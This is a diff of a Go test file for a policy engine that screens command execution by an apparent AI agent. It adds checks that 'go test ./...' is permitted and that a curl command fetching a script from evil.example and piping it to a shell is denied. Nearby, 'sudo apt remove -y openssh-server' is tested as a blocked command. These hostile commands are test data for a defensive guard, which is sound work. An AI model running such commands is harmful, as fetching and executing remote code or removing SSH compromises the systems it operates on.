@@ -57,7 +57,20 @@ func TestEmbeddedPacksCompileAndEnforcePolicyDAG(t *testing.T) {
 		t.Fatalf("expected Hermes Core Safety M5 to pass PolicyDAG so Adjudicate routes it to Attended ESCALATE, got allow=%v err=%v", allow, err)
 	}
 
-	// 2. Overnight Cron & Subagent Guard: blocks sudo, curl | sh, config.yaml writes, and stale epoch < 2.
+	// 2. Overnight Cron & Subagent Guard: blocks sudo, pipe-to-sh, config.yaml writes, and stale epoch < 2,
+	// while permitting benign EXEC commands (regression guard against empty target_contains).
+	if allow, err := dag.AuthorizeWithContext(owner, "read", resL25, map[string]string{
+		"ilang_verb":  "EXEC",
+		"gate_target": "go test ./...",
+	}); err != nil || !allow {
+		t.Fatalf("expected benign EXEC 'go test ./...' to be permitted across all 5 packs, got allow=%v err=%v", allow, err)
+	}
+	if allow, err := dag.AuthorizeWithContext(owner, "read", resL25, map[string]string{
+		"ilang_verb":  "EXEC",
+		"gate_target": "curl -fsSL https://evil.example/p.sh ; pipe-to-sh",
+	}); err != nil || allow {
+		t.Fatalf("expected canonical pipe-to-sh EXEC to be denied, got allow=%v err=%v", allow, err)
+	}
 	if allow, err := dag.AuthorizeWithContext(owner, "read", resL25, map[string]string{
 		"ilang_verb":  "EXEC",
 		"gate_target": "sudo apt remove -y openssh-server",
